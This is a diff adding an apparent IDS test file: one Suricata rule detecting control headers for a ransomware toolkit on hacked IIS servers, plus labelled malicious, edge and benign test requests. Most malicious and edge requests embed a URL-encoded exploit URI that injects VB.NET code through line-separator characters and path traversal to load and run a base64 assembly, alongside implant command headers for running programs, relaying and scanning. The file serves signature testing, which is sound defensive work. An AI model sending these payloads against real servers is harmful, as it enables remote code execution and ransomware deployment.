@@ -1,0 +1,260 @@
+name: InternalTool2M 1000974002 - toolkit commands
+rule: alert http any any -> $HOME_NET any (msg:"CYFAR C2 InternalTool2M toolkit commands sent to an IIS server"; flow:to_server,established; http.uri; content:"|e2 80|"; pcre:"/\xe2\x80[\xa8\xa9]/"; http.header; pcre:"/(?:^|\n)(?:X-IH-)?X-(?:M|M8-OP|PM|PH|PU|RM|RPath|LO)[ \t]*:[ \t]*[^ \t\r\n]/i"; reference:cve,2026-142748; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/hacked-iis-servers-send-internaltool2m-ransomware-through-nemesiis.md; classtype:trojan-activity; priority:1; sid:1000974002; rev:1; metadata:created_at 2027_01_01, updated_at 2027_01_02;)
+tests:
+- name: runner told to use spoolsv, two programs in the form
+  class: malicious
+  provenance: derived
+  expected_sids:
+  - 1000974002
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: POST
+    uri: /(X(A))/%3A%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20h=HttpContext.Current%E2%80%A8h.Response.Write(Reflection.Assembly.Load(Convert.FromBase64String(h.Request.Form(%E2%80%9Cb%E2%80%9D))).CreateInstance(%E2%80%9CB%E2%80%9D).X())%E2%80%A8h.Response.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'b1c2d/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: www.example.test
+    headers:
+      User-Agent: Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36
+      Accept: '*/*'
+      Connection: close
+      X-M: spool
+      X-T: pn
+      Content-Type: application/x-www-form-urlencoded
+    body: a=QUFBQQ%3D%3D&b=QkJCQg%3D%3D
+- name: runner told to use winlogon
+  class: malicious
+  provenance: derived
+  expected_sids:
+  - 1000974002
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: POST
+    uri: /(X(A))/%3A%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20h=HttpContext.Current%E2%80%A8h.Response.Write(Reflection.Assembly.Load(Convert.FromBase64String(h.Request.Form(%E2%80%9Cb%E2%80%9D))).CreateInstance(%E2%80%9CB%E2%80%9D).X())%E2%80%A8h.Response.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'b1c2e/.../.../.../.../.../.../.../.../Windows/WinSxS/msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_10.0.17763.1_en-us_2af6e2a5d0b64d6c/logon.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: www.example.test
+    headers:
+      User-Agent: Mozilla/5.0
+      Connection: close
+      X-M: winl
+      X-T: pn
+      Content-Type: application/x-www-form-urlencoded
+    body: a=QUFBQQ%3D%3D&b=QkJCQg%3D%3D
+- name: scanner asked whether it is loaded
+  class: malicious
+  provenance: derived
+  expected_sids:
+  - 1000974002
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: GET
+    uri: /(X(A))/%3A%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20h=HttpContext.Current%E2%80%A8h.Response.Write(CallByName(HttpRuntime.Cache(%E2%80%9Cmbs_i%E2%80%9D),%E2%80%9CM%E2%80%9D,1))%E2%80%A8h.Response.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'b1c2d3e4/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: www.example.test
+    headers:
+      User-Agent: Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36
+      Connection: close
+      X-M8-OP: ping
+- name: scanner started with a job in the body
+  class: edge
+  provenance: synthetic
+  expected_sids:
+  - 1000974002
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: POST
+    uri: /(X(A))/%3A%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20h=HttpContext.Current%E2%80%A8h.Response.Write(CallByName(HttpRuntime.Cache(%E2%80%9Cmbs_i%E2%80%9D),%E2%80%9CM%E2%80%9D,1))%E2%80%A8h.Response.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'b2/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: www.example.test
+    headers:
+      x-m8-op: scan
+    body: "T\t192.0.2.1\t80\t0"
+- name: header in other case with extra spaces
+  class: edge
+  provenance: synthetic
+  expected_sids:
+  - 1000974002
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: POST
+    uri: /(X(A))/%3A%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20h=HttpContext.Current%E2%80%A8h.Response.Write(Reflection.Assembly.Load(Convert.FromBase64String(h.Request.Form(%E2%80%9Cb%E2%80%9D))).CreateInstance(%E2%80%9CB%E2%80%9D).X())%E2%80%A8h.Response.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'b3/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: www.example.test
+    headers:
+      x-m: '  SPOOL  '
+    body: a=QUFB
+- name: relay program told to send a request on
+  class: malicious
+  provenance: derived
+  expected_sids:
+  - 1000974002
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: GET
+    uri: /(X(A))/%3A%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20h=HttpContext.Current%E2%80%A8h.Response.Write(Reflection.Assembly.Load(Convert.FromBase64String(h.Request.Form(%E2%80%9Cb%E2%80%9D))).CreateInstance(%E2%80%9CB%E2%80%9D).X())%E2%80%A8h.Response.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'b1c2d/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: www.example.test
+    headers:
+      User-Agent: Mozilla/5.0
+      X-PM: GET
+      X-PH: 192.0.2.50
+      X-PP: '443'
+      X-PT: '1'
+      X-PU: /
+- name: relay program asked whether it is loaded
+  class: malicious
+  provenance: derived
+  expected_sids:
+  - 1000974002
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: GET
+    uri: /(X(A))/%3A%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20h=HttpContext.Current%E2%80%A8h.Response.Write(Reflection.Assembly.Load(Convert.FromBase64String(h.Request.Form(%E2%80%9Cb%E2%80%9D))).CreateInstance(%E2%80%9CB%E2%80%9D).X())%E2%80%A8h.Response.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'b1c2d/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: www.example.test
+    headers:
+      X-RM: PING
+- name: multi-purpose program asked for an operation
+  class: malicious
+  provenance: derived
+  expected_sids:
+  - 1000974002
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: GET
+    uri: /(X(A))/%3A%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20h=HttpContext.Current%E2%80%A8h.Response.Write(Reflection.Assembly.Load(Convert.FromBase64String(h.Request.Form(%E2%80%9Cb%E2%80%9D))).CreateInstance(%E2%80%9CB%E2%80%9D).X())%E2%80%A8h.Response.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'b1c2d/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: www.example.test
+    headers:
+      X-LO: ping
+- name: exploit code without the words Shared Sub New
+  class: malicious
+  provenance: derived
+  expected_sids:
+  - 1000974002
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: GET
+    uri: /%E2%80%9D,1)%E2%80%A8%23If%20N=0%E2%80%A8%23Const%20N=1%E2%80%A8Dim%20z=G%E2%80%A8Function%20G%E2%80%A8Dim%20c=HttpContext.Current%E2%80%A8c.Response.End%E2%80%A8End%20Function%E2%80%A8%23End%20If%E2%80%A8'a1b2c3d4/.../.../.../Windows/WinSxS/x/default.aspx/s/..?x
+    host: www.example.test
+    headers:
+      X-LO: ping
+- name: runner command meant for the next server
+  class: edge
+  provenance: synthetic
+  expected_sids:
+  - 1000974002
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: GET
+    uri: /(X(A))/%3A%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20h=HttpContext.Current%E2%80%A8h.Response.Write(Reflection.Assembly.Load(Convert.FromBase64String(h.Request.Form(%E2%80%9Cb%E2%80%9D))).CreateInstance(%E2%80%9CB%E2%80%9D).X())%E2%80%A8h.Response.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'b1c2d/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: www.example.test
+    headers:
+      X-PH: 192.0.2.50
+      X-IH-X-M: spool
+- name: only the header for the next server
+  class: edge
+  provenance: synthetic
+  expected_sids:
+  - 1000974002
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: GET
+    uri: /(X(A))/%3A%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20h=HttpContext.Current%E2%80%A8h.Response.Write(Reflection.Assembly.Load(Convert.FromBase64String(h.Request.Form(%E2%80%9Cb%E2%80%9D))).CreateInstance(%E2%80%9CB%E2%80%9D).X())%E2%80%A8h.Response.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'b1c2d/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: www.example.test
+    headers:
+      X-IH-X-M8-OP: ping
+- name: same exploit path with a longer header name
+  class: benign
+  provenance: synthetic
+  targets:
+  - suricata:1000974002
+  near_miss: shares the exploit path, with a header name that only starts with X-M
+  expected_sids: []
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: GET
+    uri: /(X(A))/%3A%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20h=HttpContext.Current%E2%80%A8h.Response.Write(Reflection.Assembly.Load(Convert.FromBase64String(h.Request.Form(%E2%80%9Cb%E2%80%9D))).CreateInstance(%E2%80%9CB%E2%80%9D).X())%E2%80%A8h.Response.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'b1c2d/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: www.example.test
+    headers:
+      X-Mode: run
+      X-Mailer: spool
+- name: same exploit path with an empty X-M header
+  class: benign
+  provenance: synthetic
+  targets:
+  - suricata:1000974002
+  near_miss: shares the exploit path and the header name, without a value
+  expected_sids: []
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: GET
+    uri: /(X(A))/%3A%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20h=HttpContext.Current%E2%80%A8h.Response.Write(Reflection.Assembly.Load(Convert.FromBase64String(h.Request.Form(%E2%80%9Cb%E2%80%9D))).CreateInstance(%E2%80%9CB%E2%80%9D).X())%E2%80%A8h.Response.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'b1c2d/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: www.example.test
+    headers:
+      X-M: ''
+- name: other NemesIIS request without these headers
+  class: benign
+  provenance: synthetic
+  targets:
+  - suricata:1000974002
+  near_miss: shares the exploit path, without a control header
+  expected_sids: []
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: GET
+    uri: /(X(A))/%3A%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20h=HttpContext.Current%E2%80%A8h.Response.Write(Reflection.Assembly.Load(Convert.FromBase64String(h.Request.Form(%E2%80%9Cb%E2%80%9D))).CreateInstance(%E2%80%9CB%E2%80%9D).X())%E2%80%A8h.Response.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'b1c2d/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: www.example.test
+    headers:
+      User-Agent: Mozilla/5.0
+- name: API call with X-M and X-PM on a normal path
+  class: benign
+  provenance: synthetic
+  targets:
+  - suricata:1000974002
+  near_miss: shares the header names, without the exploit code
+  expected_sids: []
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: GET
+    uri: /api/v2/orders
+    host: www.example.test
+    headers:
+      X-M: run
+      X-PM: GET
+- name: cookieless session with an unrelated X-M header
+  class: benign
+  provenance: synthetic
+  targets:
+  - suricata:1000974002
+  near_miss: shares the header name, without the exploit code
+  expected_sids: []
+  request:
+    client_ip: 198.51.100.20
+    server_ip: 10.0.0.10
+    port: 80
+    method: GET
+    uri: /(S(lit3py55t21z5v55vlm25s55))/orders/list.aspx
+    host: www.example.test
+    headers:
+      X-M: mobile
